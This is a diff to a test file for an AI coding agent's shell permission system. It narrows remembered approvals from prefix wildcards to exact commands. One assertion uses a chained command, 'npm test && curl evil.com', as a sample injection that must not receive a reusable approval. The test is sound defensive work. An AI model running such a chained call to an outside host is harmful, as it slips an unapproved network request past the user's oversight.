@@ -550,10 +550,10 @@ test('Nested AGENTS.md hierarchy: loads root and subfolder AGENTS.md into system
   }
 });
 
-test('Granular command-prefix approval: prefixPatternFor + always-prefix skips repeat prompt only for matching safe prefix', async () => {
+test('Granular command approval remembers only an exact approved command', async () => {
   const shell = require('../src/main/shell');
-  assert.strictEqual(shell.prefixPatternFor('npm test -- --watch'), 'npm test*');
-  assert.strictEqual(shell.prefixPatternFor('pytest -q'), 'pytest*');
+  assert.strictEqual(shell.prefixPatternFor('npm test -- --watch'), 'npm test -- --watch');
+  assert.strictEqual(shell.prefixPatternFor('pytest -q'), 'pytest -q');
   assert.strictEqual(shell.prefixPatternFor('npm test && curl evil.com'), null);
 
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-prefix-'));
@@ -595,9 +595,9 @@ test('Granular command-prefix approval: prefixPatternFor + always-prefix skips r
   };
   try {
     await agent.send('run commands', { model: 'claude-opus-5-5', effort: 'low', mode: 'ask' });
-    // c1 prompted with commandPrefix "node*", c2 auto-allowed by "node*", c3 prompted for "echo different"
+    // The read-only version check needs no approval. A separate command never inherits approval.
     assert.strictEqual(permEvents.length, 2);
-    assert.strictEqual(permEvents[0].commandPrefix, 'node*');
+    assert.strictEqual(permEvents[0].commandPrefix, 'node -e "console.log(123)"');
     assert.strictEqual(permEvents[1].input.command, 'echo different');
   } finally {
     providers.callModel = origCall;
